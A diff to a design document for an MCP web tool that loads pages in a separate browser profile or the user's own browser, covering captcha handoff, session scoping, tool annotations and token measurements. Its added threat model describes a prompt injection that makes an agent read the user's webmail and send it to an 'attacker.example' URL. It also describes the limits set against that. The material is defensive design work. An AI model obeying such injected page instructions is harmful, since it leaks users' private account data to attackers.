@@ -94,17 +94,29 @@ automated; that is the way to Google. ssoxy reaches it two ways, in this order:
   remote debugging. Measured in headless Chrome on a local page: 2.2 s, tab closed after, a site
   not allowed refused with how to allow it.
 - DevTools over the browser's debugging port, after the user turns remote debugging on and clicks
-  Allow once per run. It covers every site, allowed or not. `--devtools auto`, the default, uses both:
+  Allow once per run. It covers every site, allowed or not. One Allow dialog at a time: tool calls
+  that need it wait for the same one and share its outcome, and a denial or a dialog left
+  unanswered stands for ten minutes, during which the user's browser counts as unreachable.
+
+`--devtools auto`, the default, uses both:
 
 - A site marked `"browser": "user"` (Google, DuckDuckGo, Google Shopping, from the measurement
   above) loads in the user's browser only. ssoxy never asks Google only to get its captcha.
 - Any other site loads in ssoxy's profile first. On a captcha, a sign-in or a consent page there,
-  the same page loads in the user's browser, and ssoxy notes the site in
-  `<data>/webtools/browsers.json` so the next request skips the profile that failed. A later
-  success in ssoxy's profile removes the note. A rate limit moves nowhere: the user's browser
-  would hit the same limit.
+  or an error, the same page loads in the user's browser, and ssoxy notes the site in
+  `<data>/webtools/browsers.json` so the next request skips the profile that failed. A noted site
+  that then fails or is refused in the user's browser gets ssoxy's profile after all, and a
+  success there removes the note. A rate limit moves nowhere: the user's browser would hit the
+  same limit. Only `auto` notes anything.
 - When the user's browser isn't reachable, the error says why and how to turn remote debugging
-  on (`chrome://inspect/#remote-debugging`), and searches leave its sites out unless named.
+  on (`chrome://inspect/#remote-debugging`), and searches leave its sites out unless named, each
+  listed under `skipped` with the reason.
+
+**The user's session only for the catalog's sites.** The user's browser, and cookies copied from
+it, serve only the hosts of the sites in the catalog and those the user lists in `webtools.allow`
+in ssoxy's config file. Any other URL, such as a link an agent passes to `fetch`, loads only in
+ssoxy's profile, and `--devtools running` refuses it. Every load goes through one function that
+also refuses anything but http and https.
 
 `--devtools dedicated` and `--devtools running` keep one browser each.
 
@@ -142,14 +154,25 @@ on cashback, is another kind: declarative steps (go to, wait, click, fill), an M
 the same catalog files, parsed by `kind`, without reshaping the kinds above; its design is the
 agent-actions work (ADR 0019, in progress).
 
-**The user is told when a page needs them.** A captcha, sign-in or consent page that ends a
-request is a tool error, and also a line on stderr and a desktop notification, once per site and
-run. When such a page showed in the user's own browser, the MCP server asks its host to open
-it for them with a URL elicitation
-([MCP 2025-11-25, Elicitation](https://modelcontextprotocol.io/specification/2025-11-25/client/elicitation)),
-if the host declared that it can, and runs the tool once more when the user accepts. A host
-without it, and the shell, get `--show-challenges`, which opens the page in a foreground tab of the
-user's browser. Nothing opens otherwise, and never for a page that answered.
+**The user answers a page that needs them, in the tab that showed it.** A captcha, sign-in or
+consent page that ends a request is a tool error, and also a line on stderr and a desktop
+notification, once per site and run. When such a page showed in the user's own browser, and the
+MCP host declared form elicitation
+([MCP 2025-11-25, Elicitation](https://modelcontextprotocol.io/specification/2025-11-25/client/elicitation)):
+
+1. ssoxy keeps that tab open and brings it to the front (`Target.activateTarget`, or
+   `chrome.tabs.update` through the extension, which acts only on tabs it opened for ssoxy).
+2. The server asks the host to tell the user to answer it there, with a form that has nothing to
+   fill. Declining ends the call.
+3. ssoxy reads the same tab every two seconds, without reloading it, for up to five minutes, and
+   stops when the host cancels the request.
+4. Once the page no longer needs the user, the tool reads it there and answers.
+
+Five minutes without an answer end the call with "don't retry right away", and the tab closes
+however the call ends. Loading the page again would cost a second challenge and could lose the
+one the user is answering. The shell, and a host without elicitation, get the same wait with
+`--show-challenges`, minus the question. Nothing comes to the front otherwise, and never for a
+page that answered.
 
 The rest:
 
@@ -158,6 +181,11 @@ The rest:
   `outputSchema`, the same JSON as its text content, and annotations: `readOnlyHint`,
   `idempotentHint`, `openWorldHint`, not destructive, and a `title`
   ([MCP 2025-11-25, Tools](https://modelcontextprotocol.io/specification/2025-11-25/server/tools)).
+  `readOnlyHint` holds: the tools only load and read pages, never click, type or submit, so they
+  change nothing on a site that a person reading the same page wouldn't. The hint is about the
+  tool's effect on its environment, not about what it reads, and the spec tells clients to treat
+  annotations from servers they don't trust as untrusted; what a signed-in page may reveal is bounded by the session
+  scope above, not by the hint.
   Markdown text in place of the JSON would have broken the spec's SHOULD for little: it measured
   8% shorter than compact JSON for a search (2,746 against 2,981 characters), and a page's
   Markdown escaped into a JSON string grows 1 to 4%. The commands print Markdown, for people. A
@@ -171,10 +199,24 @@ The rest:
 - **Small answers.** Agents pay for every token. Each tool returns the fewest characters that
   answer: rows of named fields rather than pages, no hidden elements, no URLs on links within the
   page, products `brief` (title, price, store, URL, rating, reviews) unless the agent asks for
-  `detail: full`, five products per store and 10,000 characters of a page by default, paged on
-  request. Never a screenshot. Measured against the same page as plain Markdown: a Bing search
-  2,965 characters against 8,942, ten Amazon products 3,528 against 143,515, CompareMania 1,074
-  against 38,272.
+  `detail: full`, and by default five products per store, 5,000 characters of a page (the
+  reference fetch server's default), ten of its products with their total, and 5,000 characters
+  of a site's results page. More comes on request. Never a screenshot.
+
+  Measured on 2026-12-04 in the setup above, one run each, tokens counted as characters / 4. The
+  page column is the same page's whole text as Markdown (`fetch --extract page`). A screenshot of
+  one 1280x800 screen costs 1,334 tokens, one per 28x28-pixel patch (46 x 29, by
+  [Claude's vision docs](https://platform.claude.com/docs/en/build-with-claude/vision#resolution-and-token-cost)),
+  more than any answer below, and shows only the first screen, as pixels the agent can't copy a
+  URL or price from.
+
+  | Call | Tool answer | Page's whole text |
+  |------|------------:|------------------:|
+  | `search` "rust html to markdown" (Bing, 10 results) | 913 | 2,823 |
+  | `fetch` en.wikipedia.org/wiki/Markdown, first part | 1,240 | 10,952 |
+  | `search_products` "ssd nvme 1tb", Amazon, 5 products | 436 | 33,116 |
+  | `cashback` "Magazine Luiza" (8 offers) | 269 | 9,163 |
+  | `search_site` github.com "dom query" | 1,320 | 1,801 |
 - **Pace.** At most one page load per site every 1.5 seconds, and four tabs at a time, a person's
   pace for one person's use. A product search loads its stores side by side.
 - **Name.** `ssoxy-webtools`, not `ssoxy-web`: mise's github backend picks a release asset by
@@ -197,6 +239,31 @@ The rest:
   per store; fixing it is an edit to a JSON file, not a release.
 - A user's definition is trusted like their config file: it chooses which URLs ssoxy loads, but
   it can't run code in a page.
+
+## Threat model
+
+ssoxy-webtools runs as the user, so the question is what an agent, or a page the agent reads, can
+make it do with the user's browser.
+
+- **An injected agent reading signed-in pages.** A page the agent reads can carry instructions
+  (prompt injection): fetch the user's webmail, then fetch `https://attacker.example/?d=<what it
+  read>`. ssoxy can't refuse the second fetch, which is an ordinary page load, so it limits the
+  first: the user's session serves only the catalog's hosts and the user's `webtools.allow`, and
+  those hosts are search, store and cashback pages. Every other URL loads in ssoxy's own profile,
+  which isn't signed in anywhere the user didn't sign it in. What stays: a page on a catalog host
+  that shows account data (a store's order history), and cookies copied for a sign-in wall, which
+  keep the domain they were set for, so ssoxy's profile is signed in on that whole domain. The
+  host's own approval of tool calls is the other check; the hints don't replace it.
+- **The user's account flagged for automation.** Loads in the user's browser come from their
+  account. ssoxy keeps them to what a person would do: one page per site every 1.5 seconds, four
+  tabs at a time, read-only (no click, type or submit), the user's browser only for sites that
+  need it or that turned ssoxy's profile away, and a rate limit never moves to the user's browser.
+  It never solves a captcha: the user answers it, and the answer says not to retry right away. A
+  site may still forbid automated reading in its terms at any pace; the docs say to respect them.
+- **Other local processes.** ssoxy's own browser listens on a pipe, never a port, and the
+  extension takes requests only over the owner-checked native host pipe (ADR 0002, ADR 0003).
+- **A shared site definition.** It picks which URLs load and how to read them, never code: it is
+  checked on load and shows the hosts it will load before `add` saves it.
 
 ## Deferred
 
